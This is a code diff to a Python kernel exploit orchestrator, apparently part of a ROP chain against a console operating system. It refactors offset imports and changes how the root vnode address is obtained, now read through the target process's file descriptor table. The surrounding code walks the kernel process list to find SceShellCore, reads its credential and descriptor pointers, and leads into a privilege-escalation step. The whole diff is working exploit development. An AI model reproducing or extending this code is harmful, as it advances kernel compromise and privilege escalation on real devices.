@@ -15,7 +15,7 @@ import struct
 import time
 import os
 from rop import (
-    Rop, wrap, RELAPSE_OFFSETS, RELAPSE_TUNE,
+    Rop, wrap,
     LK, N_SENDNOTIF,
     PROC_P_UCRED, PROC_P_FD, PROC_P_PID, PROC_P_DYNLIB, PROC_P_VMSPACE,
     UCRED_CR_UID, UCRED_CR_RUID, UCRED_CR_SVUID, UCRED_CR_NGROUPS,
@@ -26,6 +26,7 @@ from rop import (
 )
 from chains.relapse_stages import RelapseStageMixin
 
+from chains.relapse_offsets import RELAPSE_OFFSETS, RELAPSE_TUNE
 
 def _recv_exact(conn, n, timeout=10):
     conn.settimeout(timeout)
@@ -287,7 +288,6 @@ class RelapseOrchestrator(RelapseStageMixin):
         # ── Save OID values + read kernel globals in one batch ──
         oid_c_arg1_addr = self.kbase + ro['oid_c']['arg1']
         allproc_sym = self.kbase + self.ko['allproc']
-        rootvnode_sym = self.kbase + ro['rootvnode']
         bulk = kread32_batch([
             self.kbase + ro['oid_a']['arg1'],      # [0]
             self.kbase + ro['oid_a']['arg1'] + 4,   # [1]
@@ -296,16 +296,13 @@ class RelapseOrchestrator(RelapseStageMixin):
             oid_c_arg1_addr,                         # [4]
             oid_c_arg1_addr + 4,                     # [5]
             allproc_sym, allproc_sym + 4,            # [6,7]
-            rootvnode_sym, rootvnode_sym + 4,         # [8,9]
         ])
         saved_oid_a_arg1 = [bulk[0], bulk[1]]
         saved_oid_b_arg1 = [bulk[2], bulk[3]]
         saved_oid_c_arg1 = [bulk[4], bulk[5]]
         allproc_head = bulk[6] | (bulk[7] << 32)
-        rootvnode = bulk[8] | (bulk[9] << 32)
         _phase('oid_saves+globals')
-        print(f'  allproc:   0x{allproc_head:x}')
-        print(f'  rootvnode: 0x{rootvnode:x}')
+        print(f'  allproc: 0x{allproc_head:x}')
 
         # ── Find our process ──
         print(f'[*] Finding SceShellCore process...')
@@ -348,8 +345,10 @@ class RelapseOrchestrator(RelapseStageMixin):
             found_proc + PROC_P_DYNLIB,
         ])
         ucred, fd_ptr, dynlib = fields[0], fields[1], fields[2]
+        rootvnode = kread64(fd_ptr + ro['filedesc']['rdir'])
         _phase('allproc_walk')
         print(f'  ucred=0x{ucred:x} fd=0x{fd_ptr:x}')
+        print(f'  rootvnode=0x{rootvnode:x}')
 
         # ── Escalate privileges (batched writes) ──
         print(f'\n[*] Escalating privileges...')
